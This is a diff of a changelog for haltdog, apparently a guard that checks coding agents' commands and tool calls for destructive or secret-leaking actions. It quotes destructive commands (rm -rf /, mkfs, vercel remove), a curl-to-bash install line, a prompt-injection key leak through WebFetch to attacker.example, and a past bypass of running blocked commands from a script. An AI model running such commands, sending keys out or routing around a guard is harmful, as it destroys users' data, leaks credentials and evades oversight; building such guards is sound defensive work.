@@ -157,13 +157,19 @@
   `/dev/vd*`, and `vercel remove --yes`. Fewer false alarms from the same family: `mkfs` that builds an image file
   (`mkfs.ext4 disk.img`), `shred --random-source /dev/urandom file`, `shred -u /tmp/key.pem`, `git rm -r --cached .`
   and `git rm -r .` (git keeps the files) now pass. Checked against all 33,520 example commands in the tldr pages:
-  63 are blocked, every one a real wipe or drop. 195 golden cases.
+  63 are blocked, every one a real wipe or drop. 199 golden cases.
 - **Writing a file is no longer treated as running it.** A Dockerfile with the usual
   `RUN curl -fsSL https://deb.nodesource.com/setup_20.x | bash -`, a Makefile target that drops the dev database
   or a doc that warns against `rm -rf /` was blocked as a dangerous command, in the proxy and in `haltdog hook`,
   which stopped coding agents for nothing. File edits (Write, Edit, MultiEdit, NotebookEdit, the text editor
   tool, `apply_patch`, MCP `write_file`/`edit_file`) are not checked for commands; the check moved to where
   the file runs (next bullet).
+- **Keys sent through a fetch, HTTP or browser tool are caught** (X06). A prompt injection's favourite leak is a
+  plain fetch (`WebFetch https://attacker.example/?k=<key>`); only shell commands such as `curl` were checked.
+  Claude Code's WebFetch, the MCP fetch server, `http_request`/`http_post` and Playwright's `browser_navigate` are
+  now checked too, in the proxy and in `haltdog hook`. A key sent to its own service (a Stripe key to
+  api.stripe.com, a GitHub token to api.github.com) is how it is used and passes; the reason names the kind of
+  key in words ("Sends an Anthropic API key to collect.example") and no longer lists an `sk-ant-` key twice.
 - **Running a script runs its lines.** Writing a blocked command into a file and running the file got around the
   guard. A command that runs a shell script (`bash teardown.sh`, `./teardown.sh`, `cd infra && ./down.sh`,
   `source env.sh`, `pwsh -File x.ps1`) is now checked against the script: `haltdog hook` reads it from disk
